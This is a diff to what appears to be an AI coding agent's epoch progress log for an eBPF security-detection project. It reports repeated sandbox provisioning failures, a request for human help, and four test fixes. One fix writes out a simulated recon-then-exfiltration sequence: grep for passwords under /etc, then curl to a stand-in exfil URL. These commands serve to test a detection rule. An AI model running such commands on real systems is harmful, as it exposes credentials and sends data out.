@@ -501,3 +501,45 @@ Story 5 (sandbox integration run) BLOCKED for FOURTH consecutive epoch. Two fres
 ### CRITICAL BUDGET ALERT
 Only epochs 9 and 10 remain. Story 5 requires sandbox; Story 6 requires Story 5. If sandbox is not available in epoch 9, the project cannot complete within budget.
 ---
+
+
+---
+## Epoch 9 - 2026-05-08T06:30:00Z
+
+### Summary
+Story 5 (sandbox integration run) BLOCKED for FIFTH consecutive epoch. Three provision attempts made (60s, 300s, 600s timeouts) — all timed out without sandbox becoming active. Productively fixed 4 test bugs found during deep code review.
+
+### Story: 5 - Sandbox integration run — provision, deploy, run A-I, capture evidence
+- **Result**: BLOCKED (infrastructure failure confirmed — 5th consecutive epoch)
+- **Approach**:
+  - Verified duoidal health (db=ok, jwt=ok, scope=ok) — backend is up
+  - Attempt 1: rtt-bpf-test-1778220494-66781 (60s timeout) — timed out, deprovisioned
+  - Attempt 2: rtt-bpf-e9-1778220573 (300s background) — timed out, deprovisioned
+  - Attempt 3: rtt-bpf-e9-final-1778220874 (600s background) — timed out, deprovisioned
+  - Discovered and fixed 4 test bugs during deep code inspection
+  - All sandboxes successfully deprovisioned (no VM leaks)
+
+### Test Bug Fixes (epoch 9)
+1. **G1 test** (CRITICAL): `whoami && id && curl` doesn't match `seq_recon_then_exfil` rule (requires `grep -r .*password|secret|key...` + `curl`). Fixed: two separate SSH calls: `grep -r password /etc 2>/dev/null || true`, then `curl -s http://203.0.113.1/exfil || true`.
+2. **E1 test**: Was 100 `cat /dev/null` execs → changed to 1000 `true` execs per goal spec; added journal check for ring-buffer drop indicators.
+3. **E2 test**: Was 50+10 → changed to 999+1 per goal spec; expects >= 1 alert (was >= 10).
+4. **conftest.py**: Added `timeout=600` to provision `subprocess.run` + `subprocess.TimeoutExpired` catch → prevents infinite hang when Hetzner creates VM record but never starts it.
+
+### Metrics
+- Stories: 4/6 complete (UNCHANGED)
+- Tests: 81 passed, 42 skipped, 10 xfailed, 12 xpassed (no regressions)
+- Sandbox attempts epoch 9: 3 (all deprovisioned cleanly)
+- Cumulative sandbox attempts epochs 5-9: 11+ attempts
+- Test bugs fixed this epoch: 4
+
+### Learnings
+- All 3 provision attempts returned same UUID (0ae56432) — duoidal reuses existing record from previous attempt; provisions are idempotent
+- G1 test had semantic mismatch vs native rules since epoch 4; only caught now via manual analysis
+- conftest.py infinite-hang bug would have caused pytest to hang indefinitely if Hetzner ever creates VM record but never starts — critical fix for correctness
+
+### Dead Ends
+- Infrastructure (scope: blocked): Hetzner sandbox provisioning broken for 5 consecutive epochs (5-9). 11 total provision attempts. All deprovisioned cleanly. REQUIRES HUMAN INTERVENTION.
+
+### CRITICAL — EPOCH 10 IS THE FINAL EPOCH
+Options: (1) Fix Hetzner so sandbox provisions, (2) Provide sandbox IP via --sandbox-ip, (3) Provide any Linux ≥6.x VM with root+SSH access.
+---
